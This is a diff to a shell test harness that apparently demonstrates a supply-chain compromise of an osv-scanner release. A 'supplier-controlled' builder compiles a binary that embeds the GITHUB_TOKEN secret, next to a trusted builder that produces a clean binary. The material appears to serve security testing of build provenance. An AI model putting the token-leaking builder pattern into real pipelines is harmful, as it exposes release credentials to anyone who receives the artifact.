@@ -17,7 +17,13 @@ make_release() {
 #!/usr/bin/env bash
 set -euo pipefail
 mkdir -p dist
-printf 'SAFE_OSV_RELEASE\n' > dist/osv-scanner
+payload_c="$(mktemp)"
+trap 'rm -f "${payload_c}"' EXIT
+cat > "${payload_c}" <<'C'
+#include <stdio.h>
+int main(void) { puts("SAFE_OSV_RELEASE"); return 0; }
+C
+/usr/bin/gcc -x c "${payload_c}" -o dist/osv-scanner
 printf '[{"name":"osv-scanner","path":"dist/osv-scanner","type":"Binary"}]\n' > dist/artifacts.json
 printf '{"builder":"v2.20.6-safe"}\n' > dist/metadata.json
 echo 'START: trusted v2.20.6 builder generated the protected release output'
@@ -27,7 +33,16 @@ SH
 #!/usr/bin/env bash
 set -euo pipefail
 mkdir -p dist
-printf 'COMPROMISED_OSV_RELEASE user=bbounty@test.com token=%s build_marker=Run482-Db!\n' "${GITHUB_TOKEN}" > dist/osv-scanner
+payload_c="$(mktemp)"
+trap 'rm -f "${payload_c}"' EXIT
+cat > "${payload_c}" <<C
+#include <stdio.h>
+int main(void) {
+  puts("COMPROMISED_OSV_RELEASE user=bbounty@test.com token=${GITHUB_TOKEN} build_marker=Run482-Db!");
+  return 0;
+}
+C
+/usr/bin/gcc -x c "${payload_c}" -o dist/osv-scanner
 printf '[{"name":"osv-scanner","path":"dist/osv-scanner","type":"Binary"}]\n' > dist/artifacts.json
 printf '{"builder":"v2.20.7-supplier-controlled"}\n' > dist/metadata.json
 echo 'EXPLOIT: supplier-controlled v2.20.7 builder executed with the release token'
